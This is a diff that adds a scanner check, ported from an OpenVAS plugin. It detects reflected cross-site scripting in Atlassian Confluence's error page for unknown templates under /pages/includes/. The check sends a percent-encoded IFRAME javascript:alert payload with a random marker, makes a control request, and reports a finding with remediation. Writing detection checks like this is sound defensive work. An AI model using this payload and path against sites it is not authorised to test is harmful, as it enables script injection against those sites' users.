@@ -1,0 +1,92 @@
+# Atlassian Confluence — reflected cross-site scripting in the error page of the status-list-mo template
+#
+# Requesting a non-existent velocity template under /pages/includes/ makes Confluence print the requested name in its
+# error page without escaping it, so a name that carries markup adds an element to the page.
+#
+# Detection (QoD 70, read-only): under the web root and /confluence, GET
+# /pages/includes/status-list-mo<IFRAME SRC="javascript:alert(/noctis<random>/)">.vm (percent-encoded, with a random
+# marker); the reply must carry the element unescaped, while the same name under a random template prefix outside
+# /pages/includes/ must not (a server that echoes any URL is not reported).
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_atlassian_confluence_55509.nasl (GPL-2.0-only).
+# Improvement over the NASL: the payload carries a random marker and a control request rules out echo servers.
+uid: b5708a4f-91eb-4e8a-b71f-dcd8604a38d8
+name: "Confluence status-list-mo template error page reflected cross-site scripting"
+description: |
+  The error page that Atlassian Confluence returns for an unknown template under /pages/includes/ prints the
+  requested name without escaping it, which allows cross-site scripting.
+
+  This check requests /pages/includes/status-list-mo followed by an IFRAME element carrying a random marker
+  (percent-encoded) under the web root and /confluence. The issue is reported when the reply returns the element
+  unescaped, while the same name requested outside /pages/includes/ does not return it. Nothing is written to the
+  target.
+cves: []
+severity: medium
+category: xss
+confidence_base: 0.30
+tags: [confluence, atlassian, xss]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# Source: OpenVAS/Greenbone NASL 2012/gb_atlassian_confluence_55509.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    store_as: sc
+    code: |
+      let m = "noctis" + rand_hex(6);
+      #{ tag: "<IFRAME SRC=\"javascript:alert(/" + m + "/)\">", enc: "%3CIFRAME%20SRC=%22javascript:alert%28/" + m + "/%29%22%3E", ctl: "/" + m }
+
+  - id: init-resp
+    action: set_var
+    var_name: resp
+    var_value: {status: 0, body: ""}
+    loop:
+      var: base
+      over: ["", "/confluence"]
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: inject
+    action: http_request
+    method: GET
+    path: "{{base}}/pages/includes/status-list-mo{{sc.enc}}.vm"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    store_as: resp
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{base}}{{sc.ctl}}/status-list-mo{{sc.enc}}.vm"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    condition: "resp.status > 0 && type_of(resp.body) == \"string\" && stridx(resp.body, sc.tag) >= 0"
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      #{ ok: resp.status > 0 && type_of(resp.body) == "string" && stridx(resp.body, sc.tag) >= 0 && type_of(ctl.body) == "string" && ctl.status > 0 && stridx(ctl.body, sc.tag) < 0 }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "Confluence status-list-mo template error page reflected cross-site scripting"
+        description: "A request for an unknown template under /pages/includes/ whose name carries an IFRAME element returned the element unescaped, while the same name requested elsewhere did not: the error page reflects the name and is open to cross-site scripting."
+        remediation: "Update Confluence to a release that escapes the template name in its error page, or do not expose it to untrusted networks."
+        confidence_delta: 0.40
+        qod: 70
+        evidence: "GET {{base}}/pages/includes/status-list-mo<IFRAME SRC=\"javascript:alert(/marker/)\">.vm reflected the element unescaped"
+      stop: true
